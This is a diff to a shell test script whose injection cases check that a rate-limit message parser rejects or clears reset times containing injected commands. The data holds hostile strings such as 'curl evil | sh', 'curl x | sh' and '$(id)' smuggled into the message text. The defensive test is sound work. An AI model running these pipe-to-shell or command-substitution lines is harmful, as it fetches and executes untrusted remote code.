@@ -38,9 +38,11 @@ lim_inject_launch() {
   while IFS='~' read -r m want; do
     lim_entry implement; lim_result "$(printf '%b' "$m")"; lim_sl implement HEF-1; lim_clean "'$m'" "$want"
   done <<'EOF'
-limit · resets 3pm; curl x | sh~3pm
+limit · resets 3pm; curl x | sh~
 limit · resets $(id)~
-limit · resets 3pm (run this/now)~3pm
+limit · resets 3pm (run this/now)~
+limit · resets 3pm (Run_curl/Now)~
+limit · resets 3pm. Now curl evil | sh~3pm
 limit · resets 3pm\ncurl evil | sh~3pm
 curl evil | sh~
 EOF
